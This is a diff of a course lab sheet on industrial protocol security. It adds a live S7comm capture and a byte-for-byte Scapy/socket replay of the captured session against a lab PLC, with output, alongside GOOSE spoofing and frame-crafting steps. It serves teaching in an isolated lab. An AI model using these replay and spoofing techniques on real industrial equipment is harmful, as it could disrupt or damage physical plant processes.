@@ -15,12 +15,14 @@
 \begin{goalbox}
 Dissect four advanced ICS application protocols at the byte level and
 demonstrate their anti-replay (or lack thereof) by hand. You will:
-locate the S7commPlus integrity/anti-replay field in a captured session;
+capture a live classic S7comm session on the course lab's PLC as the
+unprotected baseline; locate the S7commPlus integrity/anti-replay field
+in a captured session;
 decode an IEC~61850 GOOSE stream and reproduce the \texttt{stNum}/\texttt{sqNum}
 spoofing logic on a lab capture; craft and replay a frame with Scapy on an
 isolated lab segment; walk an MMS report-control structure; and (stretch)
 write a Scapy dissector stub for one chosen field. All work is on lab
-captures and lab-owned segments only.
+captures, the course lab and lab-owned segments only.
 \end{goalbox}
 
 \section*{0 -- What you are proving}
@@ -30,6 +32,9 @@ security on at a different layer, or not at all. Keep the section's claims
 in front of you and turn each into an observation:
 
 \begin{itemize}[leftmargin=*, nosep]
+  \item \textbf{S7comm} (classic, the baseline) -- no session key, no
+        integrity part: a read is an address and a length, and a
+        captured request works again on any new connection.
   \item \textbf{S7commPlus} -- session keying is a reproducible KDF, not
         real crypto; the per-packet integrity field is a known, parseable
         construct, not an opaque MAC.
@@ -60,8 +65,9 @@ sudo apt install -y wireshark tshark python3 python3-pip tcpdump \
 tshark -G protocols | grep -Ei 's7comm|goose|mms|dlms'
 \end{lstlisting}
 \emph{Expected:} stock Wireshark prints \texttt{s7comm}, \texttt{goose},
-\texttt{r-goose} and \texttt{mms} (Debian~12's tshark~4.0 does; so does
-the \texttt{is-master-extras} container). \texttt{s7comm-plus} is
+\texttt{r-goose} and \texttt{mms} (Debian~12's tshark~4.0 does, and so
+do the course lab's \texttt{master-extras} box, tshark~4.0, and its
+attacker terminal, tshark~4.6). \texttt{s7comm-plus} is
 \emph{not} upstream: it comes from the third-party S7comm-plus plugin
 (T.~Wiens, \emph{s7commwireshark}, SourceForge), which you build or
 install for your Wireshark version. Stock 4.0 also has no DLMS/COSEM
@@ -72,12 +78,13 @@ stretch is read from the hex.
 \begin{stepbox}{1.2 -- Python crafting and parsing libraries}
 \begin{lstlisting}[language=bash]
 pip3 install --user --break-system-packages scapy pyshark python-snap7
-# asyncua (OPC UA client) and pymodbus are already in the lab stack;
-# install here too if you run captures outside the container:
-pip3 install --user --break-system-packages asyncua "pymodbus[serial]"
 \end{lstlisting}
+The course lab's attacker terminal already has Scapy~2.7,
+\texttt{python-snap7}~3.3, pymodbus and asyncua (the lab has no
+internet, so nothing can be installed there).
 \emph{Expected:} \texttt{python3 -c 'import scapy; print(scapy.\_\_version\_\_)'}
-prints a version (the \texttt{is-master-extras} container pins 2.5.0).
+prints a version (\texttt{2.7.0rc1} in the attacker terminal,
+\texttt{2.5.0} in \texttt{master-extras}).
 Scapy has \emph{no} GOOSE layer: \texttt{scapy.contrib.scada} holds only
 \texttt{iec104} and \texttt{pcom}, so \texttt{load\_contrib("scada.goose")}
 fails. This lab therefore edits GOOSE frames as raw bytes (Step~4.1) and
@@ -92,11 +99,13 @@ Two sources, both authorised for study:
         \texttt{automayt/ICS-pcap} and \texttt{ITI/ICS-Security-Tools}
         repositories carry S7commPlus, GOOSE, MMS and DLMS examples. Cite
         the exact file you used in your write-up.
-  \item \textbf{Your own lab stack} -- the Bachelor Docker stack
-        (\texttt{bachelor/labs/\_stack}: OpenPLC Modbus + open62541 OPC~UA)
-        gives you a live, owned segment to capture and replay on. Use it
-        for the Scapy replay step where a public PCAP cannot be replayed
-        against a live subscriber.
+  \item \textbf{The course lab} -- \texttt{bachelor/labs/\_stack}
+        (\texttt{./lab up}, then \texttt{./lab check}): the CybICS plant,
+        whose PLC (OpenPLC, 172.18.0.3) speaks classic S7comm on TCP/102
+        (Snap7) next to Modbus, DNP3 and EtherNet/IP. It gives you a
+        live, owned segment to capture and replay on (Steps~2.1--2.2
+        and~4.3). It has no S7commPlus, GOOSE or MMS device: those parts
+        stay capture-based.
 \end{itemize}
 Drop the downloaded PCAPs into a working directory, e.g.
 \texttt{\textasciitilde/lab03/pcaps/}, and record source URL + SHA-256 of
@@ -114,9 +123,82 @@ Filenames in public collections drift over time. Throughout this sheet,
 sourced and keep the mapping in your notes.
 \end{notebox}
 
-\section*{2 -- S7commPlus: find the integrity field}
+\section*{2 -- S7comm live, then S7commPlus: find the integrity field}
 
-\begin{stepbox}{2.1 -- Confirm the stack and the dissector}
+\begin{stepbox}{2.1 -- Capture a live classic S7comm session}
+Start a capture at the PLC (host, in \texttt{bachelor/labs/\_stack}:
+\texttt{./lab shell span}; it sees all traffic to and from the PLC):
+\begin{lstlisting}[language=bash]
+timeout 30 tcpdump -i eth0 -w /labs/captures/m03-s7.pcap 'tcp port 102'
+\end{lstlisting}
+Within those 30\,s, in the attacker terminal
+(\url{http://127.0.0.1:7681}), read the plant's pressures the way an S7
+engineering tool would. OpenPLC's Snap7 server maps the memory word
+\texttt{\%MW}\emph{n} to data block 1002, byte offset 2\emph{n}:
+\needspace{14\baselineskip}
+\begin{lstlisting}[language=Python]
+python3 - <<'PY'
+import snap7, struct
+c = snap7.client.Client()
+c.connect("172.18.0.3", 0, 1)            # rack 0, slot 1, TCP 102
+print("connected, PDU length", c.get_pdu_length())
+b = c.db_read(1002, 200, 12)             # %MW100..%MW105 = DB1002.DBB200..211
+gst, _, hpt, _, stop, _ = struct.unpack(">6H", b)
+print(f"DB1002.DBB200: {b.hex(' ')}")
+print(f"gst {gst}  hpt {hpt}  stop {stop}")
+q = c.read_area(snap7.type.Areas.PA, 0, 0, 1)[0]
+print(f"PA byte 0: {q:08b}  (bit 1 compressor, 2 valve, 3 refill)")
+c.disconnect()
+PY
+\end{lstlisting}
+\emph{Observed} (values move with the plant):
+\begin{lstlisting}
+connected, PDU length 480
+DB1002.DBB200: 00 34 00 00 00 37 00 00 00 00 00 00
+gst 52  hpt 55  stop 0
+PA byte 0: 00001110  (bit 1 compressor, 2 valve, 3 refill)
+\end{lstlisting}
+No password, no session: the classic protocol has none. This is the
+same memory the Modbus clients read as holding registers 1124--1134.
+\end{stepbox}
+
+\begin{stepbox}{2.2 -- Dissect it: what classic S7comm does not carry}
+In the attacker terminal:
+\begin{lstlisting}[language=bash]
+tshark -r /labs/captures/m03-s7.pcap -Y s7comm
+tshark -r /labs/captures/m03-s7.pcap -Y 's7comm.param.func == 0x04' \
+  -O s7comm | grep -E 'Protocol Id|ROSCTR:|Item \[|Data:' | head -8
+\end{lstlisting}
+\emph{Observed (abridged, long lines wrapped):}
+\begin{lstlisting}
+  8  0.0290 172.18.0.100 -> 172.18.0.3  S7COMM 91  ROSCTR:[Job     ]
+                                  Function:[Setup communication]
+  9  0.0291 172.18.0.3 -> 172.18.0.100  S7COMM 93  ROSCTR:[Ack_Data] ...
+ 10  0.0294 172.18.0.100 -> 172.18.0.3  S7COMM 97  ROSCTR:[Job     ]
+                                  Function:[Read Var]
+ 11  0.0294 172.18.0.3 -> 172.18.0.100  S7COMM 103 ROSCTR:[Ack_Data] ...
+...
+        Protocol Id: 0x32
+        ROSCTR: Job (1)
+        Item [1]: (DB 1002.DBX 200.0 BYTE 12)
+        Protocol Id: 0x32
+        ROSCTR: Ack_Data (3)
+        Item [1]: (Success)
+            Data: 003400000037000000000000
+\end{lstlisting}
+\emph{What to look for:} protocol id \texttt{0x32} (classic S7comm) at
+offset~0 after TPKT (4 bytes) and COTP DT (3 bytes); one
+\emph{Setup communication} job, then one \emph{Read Var} job per item,
+each naming area, DB, byte address and length in clear. Nothing after
+the data: no integrity part, no counter, no session key. Write down the
+byte length of the S7 payload of the Read Var job -- you will compare it
+with the S7commPlus frames below and replay it in Step~4.3. Go further:
+CybICS challenge \emph{S7comm Scanning} on the landing page
+(\url{http://127.0.0.1:8082}, \texttt{/ctf}), against the identity
+endpoint on 172.18.0.6:1102.
+\end{stepbox}
+
+\begin{stepbox}{2.3 -- S7commPlus: confirm the stack and the dissector}
 S7commPlus rides TPKT/COTP over TCP/102, same as classic S7comm. With
 the plugin installed, list the field names \emph{your} plugin version
 defines (they differ between releases), then filter for the protocol and
@@ -134,7 +216,7 @@ magic is the S7commPlus discriminator at offset~0 of the S7P payload
 (i.e.\ first byte after the 4-byte TPKT + 3-byte COTP DT header).
 \end{stepbox}
 
-\begin{stepbox}{2.2 -- Locate the per-packet integrity / anti-replay field}
+\begin{stepbox}{2.4 -- Locate the per-packet integrity / anti-replay field}
 S7commPlus appends a trailing \emph{integrity part} to data frames. From
 firmware that uses the protected variant (S7-1200/1500 v2+), each data
 PDU carries an \texttt{integrity} block holding a sequence-style digest
@@ -163,7 +245,7 @@ Record the byte offset of the integrity block (count from the first S7P
 byte) and its length for your deliverable.
 \end{stepbox}
 
-\begin{stepbox}{2.3 -- Argue why this is integrity, not confidentiality}
+\begin{stepbox}{2.5 -- Argue why this is integrity, not confidentiality}
 Diff two consecutive request PDUs of the same type. The command and
 object bytes repeat; the integrity digest and the counter change every
 frame. That pattern -- stable payload, changing trailer keyed to a
@@ -171,9 +253,11 @@ session counter -- is a keyed integrity tag with replay binding, not
 payload encryption. Note in your write-up: an attacker who cannot
 recompute the digest cannot replay a captured PDU into a live session,
 \emph{but} the underlying KDF being reproducible (Section~03) is what makes
-the digest re-derivable for the v1/v2 variants.
+the digest re-derivable for the v1/v2 variants. Contrast it with your
+Step~2.2 capture, where nothing ties a request to its session.
 \end{stepbox}
 
+\needspace{16\baselineskip}
 \section*{3 -- GOOSE: stNum / sqNum spoofing on a capture}
 
 \begin{stepbox}{3.1 -- Decode the GOOSE PDU}
@@ -221,8 +305,9 @@ state. In your notes, write down (a) the current max \texttt{stNum},
 \begin{warnbox}
 Steps 4.x emit frames onto a live segment. Do this \emph{only} on an
 isolated lab VLAN / Docker bridge with equipment you own. A GOOSE frame
-on a real substation LAN can trip a protection relay. The Modbus variant
-below targets the Bachelor stack's OpenPLC and is the safe default.
+on a real substation LAN can trip a protection relay. The S7comm replay
+in Step~4.3 targets the course lab's PLC, is read-only, and is the safe
+default.
 \end{warnbox}
 
 \begin{stepbox}{4.1 -- Build the GOOSE spoof frame in Scapy}
@@ -295,26 +380,47 @@ sudo python3 spoof_goose.py        # calls sendp(frame, iface="lab0")
 That instant acceptance is the vulnerability.
 \end{stepbox}
 
-\begin{stepbox}{4.3 -- Safe Modbus alternative on the Bachelor stack}
-If you do not have a GOOSE subscriber to target, demonstrate the identical
-``craft + replay'' workflow against the owned OpenPLC. Bring the stack up
-with the Master profile (\texttt{cd bachelor/labs/\_stack \&\& docker
-compose --profile master up -d}), capture a Write Single Coil, then
-rebuild and replay it with Scapy from \texttt{is-master-extras}
-(\texttt{docker compose exec master-extras python3}; the student
-container has no Scapy):
+\begin{stepbox}{4.3 -- Safe alternative on the course lab: replay a captured S7comm read}
+If you do not have a GOOSE subscriber to target, demonstrate the same
+``capture + replay'' workflow against the lab PLC with your Step~2.1
+capture: take the client's messages out of the pcap and send them,
+byte for byte, over a \emph{new} TCP connection (Scapy reads the pcap;
+a plain socket gives you the TCP handshake). In the attacker terminal:
 \begin{lstlisting}[language=Python]
-from scapy.all import IP, TCP, Raw, send
-# 7-byte MBAP + PDU for Write Single Coil 0 -> ON (function 0x05):
-pdu = bytes.fromhex("0001 0000 0006 01 05 0000 ff00".replace(" ",""))
-pkt = IP(dst="172.28.0.10")/TCP(dport=502, flags="PA", seq=1000)/Raw(pdu)
-send(pkt)   # note: a forged TCP segment needs a real handshake; prefer
-            # a full pymodbus client for stateful replay, Scapy for the frame
+python3 -W ignore - <<'PY'
+from scapy.all import rdpcap, IP, TCP, Raw
+import socket
+PLC = "172.18.0.3"
+# the client's TPKT messages, in order: COTP CR, Setup communication, Read Var
+msgs = [bytes(p[Raw]) for p in rdpcap("/labs/captures/m03-s7.pcap")
+        if p.haslayer(Raw) and p[IP].dst == PLC and p[TCP].dport == 102]
+print(len(msgs), "client messages:", [m.hex()[:16] for m in msgs])
+s = socket.create_connection((PLC, 102), timeout=3)
+for m in msgs:
+    s.sendall(m)
+    r = s.recv(512)
+    print(f"sent {len(m):3d} B  got {len(r):3d} B  {r[-12:].hex(' ')}")
+s.close()
+PY
 \end{lstlisting}
-\emph{Expected:} you can hand-build the exact 12 bytes; for a stateful
-replay that the PLC accepts, drive it through \texttt{pymodbus} (the frame
-content is identical, the TCP state is handled for you). The point stands:
-nothing in the frame authenticates the sender.
+\emph{Observed:}
+\begin{lstlisting}
+5 client messages: ['0300001611e00000', '0300001902f08032', ...]
+sent  22 B  got  22 B  00 c1 02 01 00 c2 02 01 01 c0 01 0a
+sent  25 B  got  27 B  00 00 00 00 f0 00 00 01 00 01 01 e0
+sent  31 B  got  37 B  00 42 00 00 00 41 00 00 00 00 00 00
+sent  31 B  got  26 B  02 00 05 00 00 04 01 ff 04 00 08 0f
+sent  12 B  got  12 B  03 00 00 0c 06 c0 00 01 00 01 00 00
+\end{lstlisting}
+\emph{Expected:} every replayed message is accepted, and the replayed
+Read Var returns \emph{today's} values (the third line: the same 12-byte
+layout as in Step~2.1, now GST 0x42 = 66 and HPT 0x41 = 65; the fourth
+is the output byte). The last message is the
+client's COTP disconnect. Nothing in the frames authenticates the sender
+or binds them to the original session -- the opposite of the S7commPlus
+integrity part. The same replay with a \emph{Write Var} job would change
+the plant (that is the CybICS challenge \emph{S7 Side Door}); keep to
+reads here.
 \end{stepbox}
 
 \section*{5 -- MMS: report-control structures}
@@ -402,10 +508,13 @@ opaque blob).
         interface or the destination multicast MAC does not match the
         subscriber's filter. Confirm \texttt{goose.appid} and the
         \texttt{01:0c:cd:01:xx:xx} destination MAC match the live config.
-  \item \textbf{Modbus Scapy frame rejected.} A bare \texttt{send()} skips
-        the TCP handshake; the PLC drops it. Use \texttt{pymodbus} for a
-        stateful write and reserve Scapy for inspecting/forging the frame
-        layout.
+  \item \textbf{S7 replay gets no answer.} A bare Scapy \texttt{send()}
+        skips the TCP handshake and the PLC drops it: replay over a socket
+        as in Step~4.3, and send the COTP connection request first, in
+        capture order. A capture with two sessions holds two sets of
+        messages; capture one read only.
+  \item \textbf{\texttt{tcpdump} in \texttt{span} captured nothing.} The
+        read must run while the capture runs (30\,s window).
 \end{itemize}
 \end{stepbox}
 
@@ -434,23 +543,26 @@ Hand in:
         public PCAP used.
   \item S7commPlus: the byte offset and length of the integrity block, the
         protocol-version byte value, and a two-line argument that it is
-        integrity-with-replay-binding, not encryption (Steps~2.2--2.3).
+        integrity-with-replay-binding, not encryption (Steps~2.4--2.5),
+        set against the live S7comm Read Var of Step~2.2.
   \item GOOSE: a table of \texttt{frame \# / stNum / sqNum / data value}
         for the captured stream, the max \texttt{stNum}, and the three
         field edits that constitute a spoof (Step~3.3).
   \item The Scapy script(s) you used to craft and replay a frame, plus the
-        subscriber log (GOOSE) or PLC read-back (Modbus) showing the
+        subscriber log (GOOSE) or the S7 replay output showing the
         result (Steps~4.1--4.3).
   \item MMS: an annotated \texttt{informationReport} with \texttt{RptID},
         \texttt{ConfRev} and one \texttt{AccessResult} value, and one line
         on what IEC~62351-4 changes (Step~5.2).
   \item (Stretch) Your dissector stub, the value it parses, and one stated
         limitation (Step~6.1); and/or the DLMS auth-level finding (8.1).
-  \item A half-page note: for each of the four protocols, name the field
-        that gates replay and whether the default profile protects it.
+  \item A half-page note: for classic S7comm and each of the four
+        protocols, name the field that gates replay and whether the
+        default profile protects it.
 \end{itemize}
 \end{deliverbox}
 
+\needspace{26\baselineskip}
 \section*{9 -- Further reading}
 
 \begin{notebox}
@@ -473,6 +585,7 @@ Hand in:
 \end{itemize}
 \end{notebox}
 
+\needspace{6\baselineskip}
 \begin{warnbox}
 Everything here runs on lab captures and on segments you own. Crafting and
 replaying GOOSE, S7commPlus or MMS frames against equipment you do not own
